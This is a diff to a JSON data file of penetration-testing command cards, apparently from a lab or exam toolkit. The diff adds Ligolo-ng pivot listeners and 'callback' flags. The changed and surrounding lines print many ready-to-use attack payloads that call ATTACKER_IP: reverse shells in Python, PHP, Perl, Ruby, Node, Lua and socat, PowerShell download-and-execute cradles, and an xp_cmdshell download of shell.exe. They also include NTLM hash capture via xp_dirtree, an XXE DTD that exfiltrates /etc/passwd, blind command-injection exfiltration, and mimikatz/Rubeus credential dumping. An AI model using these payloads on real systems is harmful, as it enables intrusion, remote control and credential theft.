@@ -5496,9 +5496,24 @@
     "id": "v3-ad-6a",
     "title": "NTLM relay",
     "why": "relay the captured auth to a host where that user is local admin and signing is off, instead of cracking it"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
    }
   ],
   "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 445 forwards to Kali.",
+    "section": "CAPTURE",
+    "route": [
+     "Writable share"
+    ]
+   },
    {
     "cmd": "smbclient //$IP/'<SHARE>' -U '<DOMAIN>\\<USER>%<PASS>'",
     "explanation": "Interactive browse of one share - works with ANY valid cred. Once inside: ls, cd <dir>, get <file>, then recurse ON and mget * for a whole folder",
@@ -5608,7 +5623,8 @@
     "route": [
      "Writable share"
     ],
-    "workflow": true
+    "workflow": true,
+    "callback": true
    },
    {
     "cmd": "sudo impacket-smbserver share . -smb2support",
@@ -5924,6 +5940,14 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 445 forwards to Kali.",
+    "section": "OPTIONAL HASH CAPTURE",
+    "route": "0 · Low privilege"
+   },
+   {
     "cmd": "EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;",
     "explanation": "Fallback if the mssqlclient helper is unavailable; requires server-level permission to change configuration.",
     "section": "COMMAND EXECUTION",
@@ -6039,7 +6063,8 @@
     "explanation": "At SQL>: if permitted, request a UNC path to your listener. The service may authenticate and reveal a NetNTLM response; capture alone is not a password.",
     "section": "OPTIONAL HASH CAPTURE",
     "route": "0 · Low privilege",
-    "fallback": true
+    "fallback": true,
+    "callback": true
    },
    {
     "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
@@ -8287,8 +8312,21 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 445 forwards to Kali."
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 80 forwards to Kali."
+   },
+   {
     "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --rfi --lhost ATTACKER_IP",
-    "explanation": "Your own tool: checks allow_url_include then tries http, ftp and SMB includes served from Kali"
+    "explanation": "Your own tool: checks allow_url_include then tries http, ftp and SMB includes served from Kali",
+    "callback": true
    },
    {
     "cmd": "impacket-smbserver share . -smb2support",
@@ -8344,7 +8382,8 @@
    },
    {
     "cmd": "curl http://ATTACKER_IP/$(whoami)",
-    "explanation": "For blind injection: nothing comes back in the page, so make the target reach you. A request for /root or /www-data in your HTTP log is the proof"
+    "explanation": "For blind injection: nothing comes back in the page, so make the target reach you. A request for /root or /www-data in your HTTP log is the proof",
+    "callback": true
    }
   ],
   "links": [
@@ -8419,6 +8458,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 80 forwards to Kali."
+   },
+   {
     "cmd": "`whoami`",
     "explanation": "Backtick substitution",
     "note": "Backticks behave like $() but are easier for a filter to spot. Try both."
@@ -8447,7 +8492,13 @@
   "conditional": {
    "when": "an input plausibly feeds a system command - a ping or traceroute box, a DNS lookup tool, a file conversion or archive feature, a hostname or filename field"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-sa-19",
@@ -9592,7 +9643,8 @@
    },
    {
     "cmd": "'; EXEC xp_dirtree '\\\\ATTACKER_IP\\share';-- -",
-    "explanation": "The fallback when you do not have sysadmin: force the service account to authenticate to your SMB listener and capture the NTLM hash from the attempt"
+    "explanation": "The fallback when you do not have sysadmin: force the service account to authenticate to your SMB listener and capture the NTLM hash from the attempt",
+    "callback": true
    }
   ],
   "links": [
@@ -9666,6 +9718,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:445 --to 127.0.0.1:445 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 445 forwards to Kali."
+   },
+   {
     "cmd": "'; EXEC xp_cmdshell 'powershell -c iwr http://ATTACKER_IP:8081/shell.exe -OutFile %TEMP%\\s.exe';-- -",
     "explanation": "Download reverse shell via xp_cmdshell",
     "note": "Download-and-run, once xp_cmdshell works. Set up your listener first and remember the target writes to C:\\\\Windows\\\\Temp, which you may need to clean up for the report."
@@ -9684,7 +9742,13 @@
   "conditional": {
    "when": "the injection point is backed by Microsoft SQL Server - identified by its error text, a version() or @@version string, or stacked queries being accepted"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-web-2",
@@ -10895,7 +10959,8 @@
   "commands": [
    {
     "cmd": "cat > evil.dtd <<'DTD'\n<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER_IP/?data=%file;'>\">\n%eval;%exfil;\nDTD",
-    "explanation": "Write the external DTD with a quoted heredoc: one parameter entity reads the file, the second smuggles it out in a URL. The quoted delimiter is what stops your shell touching the quotes and the %file; reference"
+    "explanation": "Write the external DTD with a quoted heredoc: one parameter entity reads the file, the second smuggles it out in a URL. The quoted delimiter is what stops your shell touching the quotes and the %file; reference",
+    "callback": true
    },
    {
     "cmd": "python3 -m http.server 80",
@@ -10976,9 +11041,16 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 80 forwards to Kali."
+   },
+   {
     "cmd": "cat > evil.dtd <<'DTD'\n<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER_IP/?d=%file;'>\">\n%eval;%exfil;\nDTD",
     "explanation": "Base64 variant of the same heredoc. Use this the moment the plain version fetches your DTD but never sends the data back",
-    "note": "php://filter only works when the parser is PHP. On a Java or .NET target use the plain file:// version and accept that newlines will break the URL."
+    "note": "php://filter only works when the parser is PHP. On a Java or .NET target use the plain file:// version and accept that newlines will break the URL.",
+    "callback": true
    },
    {
     "cmd": "nc -lvnp 80",
@@ -10989,7 +11061,13 @@
   "conditional": {
    "when": "the application parses XML you supply (SOAP/REST XML body, SAML, an SVG/DOCX/XLSX upload) and in-band XXE returns no entity content"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-web-16",
@@ -11007,7 +11085,8 @@
    },
    {
     "cmd": "; curl http://ATTACKER_IP/$(whoami)",
-    "explanation": "HTTP exfiltration: the output of whoami arrives as the request path in your web server log"
+    "explanation": "HTTP exfiltration: the output of whoami arrives as the request path in your web server log",
+    "callback": true
    },
    {
     "cmd": "& ping -n 5 ATTACKER_IP &",
@@ -11084,6 +11163,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 80 forwards to Kali."
+   },
+   {
     "cmd": "; wget http://ATTACKER_IP/$(cat /etc/hostname)",
     "explanation": "wget instead of curl, for a target that has one but not the other"
    },
@@ -11096,7 +11181,13 @@
   "conditional": {
    "when": "you have a parameter that plausibly feeds an OS command (a ping/traceroute/nslookup page, a file converter, a log or backup action) and the response never shows command output"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-web-18",
@@ -12923,7 +13014,8 @@
    },
    {
     "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
-    "explanation": "Python reverse shell, for a Linux target whose bash lacks /dev/tcp or where you can only run python"
+    "explanation": "Python reverse shell, for a Linux target whose bash lacks /dev/tcp or where you can only run python",
+    "callback": true
    },
    {
     "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f elf -o rev.elf",
@@ -13166,7 +13258,8 @@
    },
    {
     "cmd": "sed -i \"s/RHOST = .*/RHOST = '$IP'/; s/LHOST = .*/LHOST = ATTACKER_IP/\" exploit.py",
-    "explanation": "Step three: set target, callback and port. Python 2 syntax means 2to3 or a rewrite of print and urllib before it runs at all"
+    "explanation": "Step three: set target, callback and port. Python 2 syntax means 2to3 or a rewrite of print and urllib before it runs at all",
+    "callback": true
    },
    {
     "cmd": "python3 exploit.py $IP '<PORT>'",
@@ -17295,6 +17388,13 @@
   ],
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 443 forwards to Kali.",
+    "section": "USE THE PASSWORD"
+   },
+   {
     "cmd": "powershell -c \"Get-History; type (Get-PSReadlineOption).HistorySavePath\"",
     "explanation": "Get-History is this session only; the PSReadLine file survives Clear-History and reboots. Read both",
     "section": "PS HISTORY",
@@ -17478,7 +17578,8 @@
     "cmd": "%TEMP%\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
     "section": "USE THE PASSWORD",
     "shell": "cmd",
-    "explanation": "cmd shell: a reverse shell as that user. For a domain account add -d and the domain name. Logon failure 1326 means the password is wrong; 1385 means the account may not log on that way, so add --logon-type 8."
+    "explanation": "cmd shell: a reverse shell as that user. For a domain account add -d and the domain name. Logon failure 1326 means the password is wrong; 1385 means the account may not log on that way, so add --logon-type 8.",
+    "callback": true
    },
    {
     "cmd": "cd $env:TEMP; .\\rc.exe \"<USER>\" \"<PASS>\" cmd.exe -r \"ATTACKER_IP:443\"",
@@ -17486,10 +17587,17 @@
     "shell": "powershell",
     "explanation": "The same from PowerShell or evil-winrm.",
     "fallback": true,
-    "useWhen": "your shell is PowerShell or evil-winrm"
+    "useWhen": "your shell is PowerShell or evil-winrm",
+    "callback": true
    }
   ],
-  "seeAlso": null,
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ],
   "shells": [
    {
     "id": "cmd",
@@ -26756,6 +26864,18 @@
   "interpretation": "The listener goes up on Kali first, every time — the most common reason a payload \"does not work\" is that nothing was listening when it fired. Choose the port for egress rather than habit: 443 and 80 leave restrictive networks when 4444 does not. Then choose the language by what is on the target, not by preference, and remember that the bash /dev/tcp form needs bash specifically and a context that actually runs a shell. Quoting is the other half of the problem: these one-liners are full of characters that a web parameter, a cmd.exe wrapper or a log-injection path will mangle, and a mangled payload fails the same way a blocked one does, so when a one-liner dies instantly, suspect the delivery before the technique. A raw callback is also fragile — no job control, no tab completion, and Ctrl+C kills it — so the first thing to do with a new Linux shell is upgrade it, and on Windows prefer the ConPtyShell pair if you can host the script. From a web shell specifically: if nothing lands, it is egress first (try 80), then quoting, then payload type - change one thing at a time, and upgrade the shell the moment it arrives.",
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:8081 --to 127.0.0.1:8081 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 8081 forwards to Kali."
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 4444 forwards to Kali."
+   },
+   {
     "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > ~/evil/s.sh && cd ~/evil && python3 -m http.server 8081",
     "explanation": "Runs on KALI. The no-encoding route from a web shell: host a one-line script, then make the target fetch and pipe it (next line)",
     "callback": true
@@ -26766,29 +26886,35 @@
    },
    {
     "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
-    "explanation": "Runs on a Linux target. Python, present on most Linux boxes"
+    "explanation": "Runs on a Linux target. Python, present on most Linux boxes",
+    "callback": true
    },
    {
     "cmd": "php -r '$sock=fsockopen(\"ATTACKER_IP\",443);exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
-    "explanation": "Runs on a Linux target. PHP, useful when your execution primitive is already PHP"
+    "explanation": "Runs on a Linux target. PHP, useful when your execution primitive is already PHP",
+    "callback": true
    },
    {
     "cmd": "perl -e 'use Socket;$i=\"ATTACKER_IP\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'",
-    "explanation": "Runs on a Linux target. Perl, which is on older systems that have no python3"
+    "explanation": "Runs on a Linux target. Perl, which is on older systems that have no python3",
+    "callback": true
    },
    {
     "cmd": "ruby -rsocket -e'f=TCPSocket.open(\"ATTACKER_IP\",443).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
-    "explanation": "Runs on a Linux target. Ruby"
+    "explanation": "Runs on a Linux target. Ruby",
+    "callback": true
    },
    {
     "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/powercat.ps1');powercat -c ATTACKER_IP -p 4444 -e cmd\"",
     "explanation": "Runs on a Windows target. Powercat, a PowerShell netcat — no binary on disk, but the script has to come from your HTTP server",
-    "note": "Requires the .ps1 to be reachable on your HTTP server, and these public scripts are the ones AMSI flags most readily."
+    "note": "Requires the .ps1 to be reachable on your HTTP server, and these public scripts are the ones AMSI flags most readily.",
+    "callback": true
    },
    {
     "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress ATTACKER_IP -Port 4444\"",
     "explanation": "Runs on a Windows target. Nishang's Invoke-PowerShellTcp, a full interactive PowerShell shell",
-    "note": "Same caveat: hosted script, and well known to AMSI."
+    "note": "Same caveat: hosted script, and well known to AMSI.",
+    "callback": true
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
@@ -26803,7 +26929,8 @@
    {
     "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP:8081/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell -RemoteIp ATTACKER_IP -RemotePort 4444 -Rows 40 -Cols 120\"",
     "explanation": "Runs on a Windows target. ConPtyShell, which gives a genuinely interactive Windows shell with tab completion. Pair it with the stty listener above",
-    "note": "Only works paired with the stty raw listener. Catching it with a plain nc gives you a garbled terminal."
+    "note": "Only works paired with the stty raw listener. Catching it with a plain nc gives you a garbled terminal.",
+    "callback": true
    }
   ],
   "seeAlso": [
@@ -26966,9 +27093,16 @@
   "interpretation": "The ordering matters and the two halves run in different places: the PTY spawn happens in the target's shell, then you suspend with Ctrl+Z on Kali, run the stty line on Kali, and the shell comes back fully interactive. Setting the window size afterwards stops curses programs and long commands from wrapping wrongly. The failure mode to know in advance: once you have put your terminal into raw mode, a shell that dies leaves your local terminal unusable — no echo, no newlines — and the fix is to type reset and press Enter, blind. For Windows targets none of the PTY trick applies; rlwrap on the listener is the practical improvement, and ConPtyShell is the real fix. Dropping an SSH key is a different goal from this card's: it buys you a stable way back in, but it also writes to disk on the target, so treat it as deliberate persistence.",
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 443 forwards to Kali."
+   },
+   {
     "cmd": "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:443",
     "explanation": "Runs on the TARGET. A socat callback that is fully interactive from the first keystroke, if socat is present there",
-    "note": "Requires socat on the target, which usually means transferring a static build first."
+    "note": "Requires socat on the target, which usually means transferring a static build first.",
+    "callback": true
    },
    {
     "cmd": "socat file:`tty`,raw,echo=0 tcp-listen:443",
@@ -26981,7 +27115,13 @@
    }
   ],
   "install": "rlwrap is not installed on a default Kali: sudo apt install rlwrap.",
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-shell-3",
@@ -27360,7 +27500,8 @@
   "commands": [
    {
     "cmd": "perl -e 'use Socket;$i=\"ATTACKER_IP\";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'",
-    "explanation": "Perl. Present on almost every Linux system, including minimal and older ones, and the first thing to try after bash and python"
+    "explanation": "Perl. Present on almost every Linux system, including minimal and older ones, and the first thing to try after bash and python",
+    "callback": true
    }
   ],
   "links": [
@@ -27400,21 +27541,36 @@
   "interpretation": "This card is the answer to \"nothing I tried is installed\", so the first step is to find out what is actually there before pasting one-liners; the interpreter that exists on the box is usually tied to what the box does, and a web application's language is the best guess. All four still need a listener up on Kali first, and all four inherit the same quoting hazard as any one-liner — the nested quotes here are heavier than most, so deliver them through a file if your execution primitive mangles them. None of these gives you a TTY, so upgrade the shell as soon as it lands.",
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 443 forwards to Kali."
+   },
+   {
     "cmd": "ruby -rsocket -e'f=TCPSocket.open(\"ATTACKER_IP\",443).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'",
     "explanation": "Ruby, on a box that hosts a Ruby application",
-    "note": "Usually only present where a Ruby application is deployed."
+    "note": "Usually only present where a Ruby application is deployed.",
+    "callback": true
    },
    {
     "cmd": "node -e '(function(){var net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]);var client=new net.Socket();client.connect(443,\"ATTACKER_IP\",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});})()'",
-    "explanation": "Node.js, which turns up on modern JavaScript application servers"
+    "explanation": "Node.js, which turns up on modern JavaScript application servers",
+    "callback": true
    },
    {
     "cmd": "lua -e \"require('socket');require('os');t=socket.tcp();t:connect('ATTACKER_IP','443');os.execute('/bin/sh -i <&3 >&3 2>&3');\"",
     "explanation": "Lua, uncommon as a general interpreter",
-    "note": "Needs the luasocket module, which is often not installed even where the lua binary is."
+    "note": "Needs the luasocket module, which is often not installed even where the lua binary is.",
+    "callback": true
    }
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v3-shell-2",
@@ -32658,10 +32814,23 @@
    },
    {
     "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' -l /var/log/apache2/access.log --lhost ATTACKER_IP --lport 443",
-    "explanation": "Log poisoning against a log you confirmed readable: injects the User-Agent canary, confirms execution, then offers the reverse shell with your listener filled in"
+    "explanation": "Log poisoning against a log you confirmed readable: injects the User-Agent canary, confirms execution, then offers the reverse shell with your listener filled in",
+    "callback": true
    }
   ],
   "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For RFI through a pivot, run this at the Ligolo proxy prompt on the agent in the target network. Set Callback IP to that pivot host’s internal address."
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a pivoted target, run this in the Ligolo proxy on the agent in the target network. Set workspace Callback IP to that pivot host’s internal address. Port 443 forwards to Kali."
+   },
    {
     "cmd": "webrecon -t $IP:<PORT> --mode full --exam",
     "explanation": "A web server on another port, with the JavaScript and path scan added. quick is passive only"
@@ -32680,7 +32849,8 @@
    },
    {
     "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --rfi --lhost ATTACKER_IP",
-    "explanation": "RFI: http, ftp and SMB vectors after an allow_url_include check, serving the include from Kali"
+    "explanation": "RFI: http, ftp and SMB vectors after an allow_url_include check, serving the include from Kali",
+    "callback": true
    },
    {
     "cmd": "lfirecon -t 'http://$IP/index.php?page=FUZZ' --blind",
@@ -32720,7 +32890,13 @@
    "lfirecon",
    "markprobe"
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for an internal callback"
+   }
+  ]
  },
  {
   "id": "v4-tool-markkit",
@@ -32746,10 +32922,17 @@
    },
    {
     "cmd": "wget http://ATTACKER_IP/markpeas.py -O /tmp/mp.py && python3 /tmp/mp.py --auto --exam --lhost ATTACKER_IP",
-    "explanation": "On the Linux target: privesc enumeration with confidence tiers and the GTFOBins payload for each hit. --auto because a reverse shell has no TTY"
+    "explanation": "On the Linux target: privesc enumeration with confidence tiers and the GTFOBins payload for each hit. --auto because a reverse shell has no TTY",
+    "callback": true
    }
   ],
   "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "client": "ligolo",
+    "workflow": true,
+    "explanation": "For a target behind the pivot, run this at the Ligolo proxy prompt and set Callback IP to the pivot host’s internal address before using the --lhost command."
+   },
    {
     "cmd": "powershell -ep bypass -f markad-standalone.ps1 -Auto -Wordlist rockyou.txt",
     "explanation": "On the Windows target with Rubeus.exe and mimikatz.exe under C:\\Tools: Kerberoast, AS-REP, then LSASS, SAM, DPAPI and DCSync if admin, with hashes split per hashcat mode and the crack command printed. -Man prints the raw Rubeus and mimikatz commands and runs nothing",
